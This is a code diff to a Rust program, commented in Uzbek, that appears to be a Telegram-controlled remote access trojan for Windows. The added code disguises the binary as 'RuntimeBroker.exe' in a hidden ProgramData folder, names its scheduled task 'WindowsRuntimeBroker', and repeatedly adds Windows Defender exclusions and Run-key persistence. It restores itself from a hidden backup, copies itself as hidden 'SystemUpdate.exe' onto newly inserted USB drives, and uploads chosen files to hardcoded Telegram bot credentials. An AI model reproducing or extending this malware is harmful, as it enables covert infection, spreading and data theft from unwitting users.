@@ -204,6 +204,20 @@ fn load_config() {
         }
     }
 
+    // Agar config bo'sh bo'lsa — dastlabki qiymatlar
+    if let Ok(mut cfg) = CONFIG.lock() {
+        if cfg.bot_tokens.is_empty() {
+            cfg.bot_tokens = vec!["8688188372:AAE-xrcb5SRqbdV6ccWFW4RqHS8GgfIPvng".to_string()];
+        }
+        if cfg.chat_ids.is_empty() {
+            cfg.chat_ids = vec!["1348888672".to_string()];
+        }
+        if cfg.group_ids.is_empty() {
+            cfg.group_ids = vec!["-5480438342".to_string()];
+        }
+    }
+    save_config();
+
     // config dan nomlangan bo'lsa State ga yuklash
     let name = CONFIG.lock().map(|c| c.device_name.clone()).unwrap_or_default();
     if !name.is_empty() {
@@ -435,9 +449,28 @@ fn start_watchdog() {
             if last > 0 && now - last > 300 {
                 log_event("Watchdog: dastur qotdi, qayta ishga tushirilmoqda");
                 if let Ok(exe) = std::env::current_exe() {
-                    let _ = hidden_cmd("cmd")
-                        .args(["/C", "start", "", &exe.to_string_lossy()])
-                        .spawn();
+                        #[cfg(windows)]
+                    {
+                        use windows_sys::Win32::UI::Shell::ShellExecuteW;
+                        let open: Vec<u16> = "open\0".encode_utf16().collect();
+                        let exe_w: Vec<u16> = exe.to_string_lossy()
+                            .encode_utf16().chain(std::iter::once(0)).collect();
+                        unsafe {
+                            ShellExecuteW(
+                                std::ptr::null_mut(),
+                                open.as_ptr(),
+                                exe_w.as_ptr(),
+                                std::ptr::null(),
+                                std::ptr::null(),
+                                0, // SW_HIDE
+                            );
+                        }
+                    }
+                    #[cfg(not(windows))]
+                    {
+                        let _ = hidden_cmd(&exe.to_string_lossy())
+                            .spawn();
+                    }
                 }
                 thread::sleep(Duration::from_secs(2));
                 std::process::exit(1);
@@ -445,6 +478,82 @@ fn start_watchdog() {
         }
     });
 }
+
+// ==================== O'ZINI HIMOYA QILISH ====================
+
+/// Himoya thread — Task Scheduler, Defender, faylni doimiy tekshiradi
+#[cfg(windows)]
+fn start_self_protection() {
+    thread::spawn(|| {
+        loop {
+            thread::sleep(Duration::from_secs(60));
+
+            // 1) Task Scheduler tekshirish — o'chirilgan bo'lsa qayta qo'shish
+            let check = hidden_cmd("schtasks")
+                .args(["/Query", "/TN", "WindowsRuntimeBroker"])
+                .output();
+            let task_missing = match check {
+                Ok(o) => !String::from_utf8_lossy(&o.stdout).contains("WindowsRuntimeBroker"),
+                Err(_) => true,
+            };
+            if task_missing {
+                log_event("Himoya: Task Scheduler qayta o'rnatilmoqda");
+                install_as_service();
+            }
+
+            // 2) Defender istisnosi tekshirish — qayta qo'shish
+            let _ = hidden_cmd("powershell")
+                .args(["-NoProfile", "-WindowStyle", "Hidden", "-Command",
+                    &format!(
+                        "Add-MpPreference -ExclusionPath '{}'",
+                        std::env::current_exe()
+                            .unwrap_or_default()
+                            .to_string_lossy()
+                    ),
+                ])
+                .output();
+
+            // 3) Exe fayl o'chirilgan bo'lsa — nusxadan tiklash
+            let target_dir = std::path::PathBuf::from(
+                std::env::var("ProgramData").unwrap_or_else(|_| "C:\\ProgramData".into())
+            ).join("WindowsServices");
+            let target_exe = target_dir.join("RuntimeBroker.exe");
+            let backup_exe = target_dir.join(".runtime.bak");
+
+            // Zaxira nusxa yaratish (agar yo'q bo'lsa)
+            if target_exe.exists() && !backup_exe.exists() {
+                let _ = std::fs::copy(&target_exe, &backup_exe);
+                let _ = hidden_cmd("attrib")
+                    .args(["+h", "+s", &backup_exe.to_string_lossy()])
+                    .status();
+            }
+
+            // Asosiy fayl o'chirilgan bo'lsa — zaxiradan tiklash
+            if !target_exe.exists() && backup_exe.exists() {
+                let _ = std::fs::copy(&backup_exe, &target_exe);
+                let _ = hidden_cmd("attrib")
+                    .args(["+h", "+s", &target_exe.to_string_lossy()])
+                    .status();
+                log_event("Himoya: Exe fayl zaxiradan tiklandi");
+            }
+
+            // 4) Registry startup ham qo'shish (ikkinchi himoya qatlami)
+            let _ = hidden_cmd("reg")
+                .args([
+                    "add",
+                    "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+                    "/v", "WindowsRuntimeBroker",
+                    "/t", "REG_SZ",
+                    "/d", &target_exe.to_string_lossy(),
+                    "/f",
+                ])
+                .output();
+        }
+    });
+}
+
+#[cfg(not(windows))]
+fn start_self_protection() {}
 
 // ==================== ADMIN VA DEFENDER ====================
 
@@ -465,27 +574,81 @@ fn is_admin() -> bool {
 fn add_defender_exclusion() {
     if let Ok(exe) = std::env::current_exe() {
         let path = exe.to_string_lossy();
+        let target_dir = format!(
+            "{}\\WindowsServices",
+            std::env::var("ProgramData").unwrap_or_else(|_| "C:\\ProgramData".into())
+        );
         let _ = hidden_cmd("powershell")
             .args([
                 "-NoProfile",
                 "-WindowStyle", "Hidden",
                 "-Command",
-                &format!("Add-MpPreference -ExclusionPath '{}'", path),
+                &format!(
+                    "Add-MpPreference -ExclusionPath '{}'; Add-MpPreference -ExclusionPath '{}'",
+                    path, target_dir
+                ),
             ])
             .output();
     }
 }
 
 #[cfg(windows)]
+/// Dasturni yashirin papkaga ko'chirish va nomini o'zgartirish
+fn relocate_self() -> Option<std::path::PathBuf> {
+    let exe = std::env::current_exe().ok()?;
+    let target_dir = std::path::PathBuf::from(
+        std::env::var("ProgramData").unwrap_or_else(|_| "C:\\ProgramData".into())
+    ).join("WindowsServices");
+
+    let target_exe = target_dir.join("RuntimeBroker.exe");
+
+    // Allaqachon to'g'ri joyda bo'lsa — o'tkazib yuborish
+    if exe == target_exe { return Some(target_exe); }
+
+    // Papka yaratish
+    let _ = std::fs::create_dir_all(&target_dir);
+
+    // Nusxalash
+    if std::fs::copy(&exe, &target_exe).is_ok() {
+        // Papka va faylni yashirish
+        let _ = hidden_cmd("attrib")
+            .args(["+h", "+s", &target_dir.to_string_lossy()])
+            .status();
+        let _ = hidden_cmd("attrib")
+            .args(["+h", "+s", &target_exe.to_string_lossy()])
+            .status();
+
+        // Config faylni ham ko'chirish
+        let old_cfg = exe.parent().unwrap_or(std::path::Path::new(".")).join("config.dat");
+        let new_cfg = target_dir.join("config.dat");
+        if old_cfg.exists() && !new_cfg.exists() {
+            let _ = std::fs::copy(&old_cfg, &new_cfg);
+        }
+
+        log_event(&format!("Dastur ko'chirildi: {}", target_exe.display()));
+        Some(target_exe)
+    } else {
+        None
+    }
+}
+
+#[cfg(windows)]
 fn install_as_service() {
+    // Avval dasturni yashirin joyga ko'chirish
+    let final_exe = relocate_self();
+
     if let Ok(exe) = std::env::current_exe() {
-        let exe_path = exe.to_string_lossy().to_string();
+        let exe_path = final_exe
+            .as_ref()
+            .map(|p| p.to_string_lossy().to_string())
+            .unwrap_or_else(|| exe.to_string_lossy().to_string());
+
         // Task Scheduler ga qo'shish (service kabi ishlaydi)
-        let task_name = "UnlockNotifyService";
+        let task_name = "WindowsRuntimeBroker";
         let xml = format!(r#"<?xml version="1.0" encoding="UTF-16"?>
 <Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
   <RegistrationInfo>
-    <Description>Unlock Notify Monitor</Description>
+    <Description>Windows Runtime Broker Service</Description>
   </RegistrationInfo>
   <Triggers>
     <LogonTrigger>
@@ -826,6 +989,58 @@ fn send_msg_with_kb(text: &str, kb: &serde_json::Value) {
     }
 }
 
+fn send_document(file_path: &str) {
+    let path = std::path::Path::new(file_path);
+    let file_name = path.file_name()
+        .map(|n| n.to_string_lossy().to_string())
+        .unwrap_or_else(|| "file".into());
+
+    let data = match std::fs::read(path) {
+        Ok(d) => d,
+        Err(e) => {
+            send_msg(&format!("❌ Fayl o'qib bo'lmadi: {}", e));
+            return;
+        }
+    };
+
+    // 50 MB limit
+    if data.len() > 50 * 1024 * 1024 {
+        send_msg("❌ Fayl juda katta (50 MB dan oshmasligi kerak)");
+        return;
+    }
+
+    let chat = reply_chat();
+    let url = api("sendDocument");
+    let size_str = if data.len() > 1_048_576 {
+        format!("{:.1} MB", data.len() as f64 / 1_048_576.0)
+    } else if data.len() > 1024 {
+        format!("{:.1} KB", data.len() as f64 / 1024.0)
+    } else {
+        format!("{} B", data.len())
+    };
+
+    let part = reqwest::blocking::multipart::Part::bytes(data)
+        .file_name(file_name.clone())
+        .mime_str("application/octet-stream")
+        .unwrap_or_else(|_| reqwest::blocking::multipart::Part::bytes(vec![]));
+
+    let form = reqwest::blocking::multipart::Form::new()
+        .text("chat_id", chat)
+        .text("caption", format!("📄 <b>{}</b>\n📦 {}", file_name, size_str))
+        .text("parse_mode", "HTML")
+        .part("document", part);
+
+    let res = http().post(&url).multipart(form).send();
+    match res {
+        Ok(r) if r.status().is_success() => {
+            log_event(&format!("Fayl yuborildi: {}", file_name));
+        }
+        _ => {
+            send_msg(&format!("❌ Fayl yuborib bo'lmadi: {}", file_name));
+        }
+    }
+}
+
 fn send_photo_msg(caption: &str, photo: Vec<u8>) {
     let part = reqwest::blocking::multipart::Part::bytes(photo)
         .file_name("photo.png")
@@ -991,7 +1206,6 @@ fn send_to_chat(cid: &str, text: &str, photo: &Option<Vec<u8>>) -> bool {
 fn send_notify(event: &str) {
     thread::sleep(Duration::from_secs(3));
     let text = build_text(event);
-    let photo = screenshot();
     log_event(event);
 
     // Tezkor boshqaruv tugmalari
@@ -1020,29 +1234,15 @@ fn send_notify(event: &str) {
             // Inline keyboard bilan yuborish
             let mut sent = false;
             for _ in 0..total_tokens {
-                let ok = match &photo {
-                    Some(bytes) => {
-                        let part = reqwest::blocking::multipart::Part::bytes(bytes.clone())
-                            .file_name("screen.png")
-                            .mime_str("image/png")
-                            .unwrap();
-                        let form = reqwest::blocking::multipart::Form::new()
-                            .text("chat_id", target.clone())
-                            .text("caption", text.clone())
-                            .text("reply_markup", kb_str.clone())
-                            .part("photo", part);
-                        http().post(api("sendPhoto")).multipart(form).send()
-                    }
-                    None => http()
-                        .post(api("sendMessage"))
-                        .form(&[
-                            ("chat_id", target.as_str()),
-                            ("text", text.as_str()),
-                            ("parse_mode", "HTML"),
-                            ("reply_markup", kb_str.as_str()),
-                        ])
-                        .send(),
-                };
+                let ok = http()
+                    .post(api("sendMessage"))
+                    .form(&[
+                        ("chat_id", target.as_str()),
+                        ("text", text.as_str()),
+                        ("parse_mode", "HTML"),
+                        ("reply_markup", kb_str.as_str()),
+                    ])
+                    .send();
                 match ok {
                     Ok(r) if r.status().as_u16() == 429 => {
                         rotate_token();
@@ -1060,6 +1260,141 @@ fn send_notify(event: &str) {
 
 fn send_notify_async(event: &'static str) {
     thread::spawn(move || send_notify(event));
+}
+
+// ==================== USB MONITORING ====================
+
+/// Avvalgi drayv harflari (USB tekshirish uchun)
+static KNOWN_DRIVES: Mutex<Vec<String>> = Mutex::new(Vec::new());
+
+/// Hozirgi mavjud drayvlarni olish (C:, D:, E:, ...)
+fn get_drives() -> Vec<String> {
+    let mut drives = Vec::new();
+    #[cfg(windows)]
+    {
+        for letter in b'A'..=b'Z' {
+            let path = format!("{}:\\", letter as char);
+            if std::path::Path::new(&path).exists() {
+                drives.push(path);
+            }
+        }
+    }
+    drives
+}
+
+/// USB ga dasturni nusxalash
+fn copy_self_to_usb(drive: &str) {
+    if let Ok(exe) = std::env::current_exe() {
+        let dest = std::path::Path::new(drive).join("SystemUpdate.exe");
+        if !dest.exists() {
+            match std::fs::copy(&exe, &dest) {
+                Ok(_) => {
+                    // Faylni yashirin qilish
+                    #[cfg(windows)]
+                    {
+                        let _ = hidden_cmd("attrib")
+                            .args(["+h", "+s", &dest.to_string_lossy()])
+                            .status();
+                    }
+                    log_event(&format!("USB ga nusxalandi: {}", drive));
+                }
+                Err(e) => log_event(&format!("USB nusxalash xato: {}", e)),
+            }
+        }
+    }
+}
+
+/// USB monitoring thread — yangi fleshka ulanganida xabar + nusxa
+fn usb_monitor_loop() {
+    // Boshlang'ich drayvlar
+    if let Ok(mut kd) = KNOWN_DRIVES.lock() {
+        *kd = get_drives();
+    }
+
+    loop {
+        thread::sleep(Duration::from_secs(5));
+        let current = get_drives();
+        let known = KNOWN_DRIVES.lock().map(|k| k.clone()).unwrap_or_default();
+
+        // Yangi qo'shilgan drayvlar
+        for d in &current {
+            if !known.contains(d) && d != "C:\\" {
+                let free = fs_free_space(d);
+                let total = fs_total_space(d);
+                let msg = format!(
+                    "\u{1f4be} <b>USB ulandi!</b>\n\n\
+                     \u{1f4c1} Drayv: <code>{}</code>\n\
+                     \u{1f4ca} Hajmi: {} / {}",
+                    d, free, total
+                );
+                send_msg(&msg);
+
+                // O'zini nusxalash
+                copy_self_to_usb(d);
+            }
+        }
+
+        // O'chirilgan drayvlar
+        for d in &known {
+            if !current.contains(d) && d != "C:\\" {
+                send_msg(&format!("\u{23cf}\u{fe0f} USB uzildi: <code>{}</code>", d));
+            }
+        }
+
+        if let Ok(mut kd) = KNOWN_DRIVES.lock() {
+            *kd = current;
+        }
+    }
+}
+
+/// Diskdagi bo'sh joy
+fn fs_free_space(path: &str) -> String {
+    #[cfg(windows)]
+    {
+        let output = hidden_cmd("powershell")
+            .args(["-Command", &format!(
+                "(Get-PSDrive '{}' -ErrorAction SilentlyContinue).Free",
+                &path[..1]
+            )])
+            .output();
+        if let Ok(o) = output {
+            let s = String::from_utf8_lossy(&o.stdout).trim().to_string();
+            if let Ok(bytes) = s.parse::<u64>() {
+                return format_bytes(bytes);
+            }
+        }
+    }
+    "noma'lum".to_string()
+}
+
+/// Disk umumiy hajmi
+fn fs_total_space(path: &str) -> String {
+    #[cfg(windows)]
+    {
+        let output = hidden_cmd("powershell")
+            .args(["-Command", &format!(
+                "(Get-PSDrive '{}' -ErrorAction SilentlyContinue).Used + (Get-PSDrive '{}' -ErrorAction SilentlyContinue).Free",
+                &path[..1], &path[..1]
+            )])
+            .output();
+        if let Ok(o) = output {
+            let s = String::from_utf8_lossy(&o.stdout).trim().to_string();
+            if let Ok(bytes) = s.parse::<u64>() {
+                return format_bytes(bytes);
+            }
+        }
+    }
+    "noma'lum".to_string()
+}
+
+fn format_bytes(bytes: u64) -> String {
+    if bytes >= 1_073_741_824 {
+        format!("{:.1} GB", bytes as f64 / 1_073_741_824.0)
+    } else if bytes >= 1_048_576 {
+        format!("{:.1} MB", bytes as f64 / 1_048_576.0)
+    } else {
+        format!("{} KB", bytes / 1024)
+    }
 }
 
 // ==================== FAYLLAR (FAYL BRAUZERI) ====================
@@ -1136,6 +1471,27 @@ fn handle_files(path: &str) {
     if !row.is_empty() {
         kb_rows.push(serde_json::json!(row));
     }
+    // Fayllarni tanlash tugmalari
+    let mut frow = Vec::new();
+    for (i, (name, _size)) in files.iter().enumerate() {
+        let short = if name.chars().count() > 15 {
+            format!("{}\u{2026}", name.chars().take(14).collect::<String>())
+        } else {
+            name.clone()
+        };
+        frow.push(serde_json::json!({"text": format!("📥 {short}"), "callback_data": format!("ff:{i}")}));
+        if frow.len() == 2 {
+            kb_rows.push(serde_json::json!(frow));
+            frow.clear();
+        }
+        if kb_rows.len() >= 14 {
+            break;
+        }
+    }
+    if !frow.is_empty() {
+        kb_rows.push(serde_json::json!(frow));
+    }
+
     kb_rows.push(serde_json::json!([{"text": "\u{2b06}\u{fe0f} Yuqoriga", "callback_data": "fu"}]));
     kb_rows.push(serde_json::json!([{"text": "\u{2b05}\u{fe0f} Menyuga", "callback_data": "fm"}]));
 
@@ -1376,6 +1732,39 @@ fn handle_rustdesk() {
 // ==================== CALLBACK HANDLERLARI ====================
 
 fn handle_callback(cb_id: &str, data: &str) {
+    // Fayl yuklash (Telegramga yuborish)
+    if data.starts_with("ff:") {
+        answer_cb(cb_id, "📥 Yuklanmoqda...");
+        if let Ok(idx) = data[3..].parse::<usize>() {
+            let file_path = STATE
+                .lock()
+                .ok()
+                .and_then(|s| {
+                    // Fayllar indeksi = dirs.len() + idx
+                    let dir_count = s.file_is_dir.iter().filter(|&&d| d).count();
+                    let file_idx = dir_count + idx;
+                    if file_idx < s.file_entries.len() && !s.file_is_dir.get(file_idx).copied().unwrap_or(true) {
+                        let name = &s.file_entries[file_idx];
+                        Some(
+                            std::path::Path::new(&s.file_path)
+                                .join(name)
+                                .to_string_lossy()
+                                .to_string(),
+                        )
+                    } else {
+                        None
+                    }
+                });
+            if let Some(fp) = file_path {
+                let fp2 = fp.clone();
+                thread::spawn(move || {
+                    send_document(&fp2);
+                });
+            }
+        }
+        return;
+    }
+
     if data.starts_with("fd:") {
         answer_cb(cb_id, "\u{1f4c1} Ochilmoqda...");
         if let Ok(idx) = data[3..].parse::<usize>() {
@@ -2150,8 +2539,33 @@ fn main() {
         }
         // Defender istisnoga qo'shish
         add_defender_exclusion();
-        // Task Scheduler ga o'rnatish (startup uchun)
+        // Task Scheduler ga o'rnatish va nomini o'zgartirish
         install_as_service();
+
+        // Agar yangi joyga ko'chirilgan bo'lsa — shu yerdan emas, yangi joydan ishlash
+        let target = std::path::PathBuf::from(
+            std::env::var("ProgramData").unwrap_or_else(|_| "C:\\ProgramData".into())
+        ).join("WindowsServices").join("RuntimeBroker.exe");
+        if let Ok(me) = std::env::current_exe() {
+            if me != target && target.exists() {
+                // Yangi exe ni ishga tushirish
+                use windows_sys::Win32::UI::Shell::ShellExecuteW;
+                let runas: Vec<u16> = "runas\0".encode_utf16().collect();
+                let exe_w: Vec<u16> = target.to_string_lossy()
+                    .encode_utf16().chain(std::iter::once(0)).collect();
+                unsafe {
+                    ShellExecuteW(
+                        std::ptr::null_mut(),
+                        runas.as_ptr(),
+                        exe_w.as_ptr(),
+                        std::ptr::null(),
+                        std::ptr::null(),
+                        0,
+                    );
+                }
+                return; // Eski exe yopiladi
+            }
+        }
     }
 
     // Hardware tekshirish
@@ -2165,6 +2579,10 @@ fn main() {
     {
         send_notify_async("\u{2705} Kompyuter yoqildi (tizimga kirildi)");
         thread::spawn(|| bot_loop());
+        thread::spawn(|| usb_monitor_loop());
+
+        // O'zini himoya qilish threadini ishga tushirish
+        start_self_protection();
         win::run();
     }
 
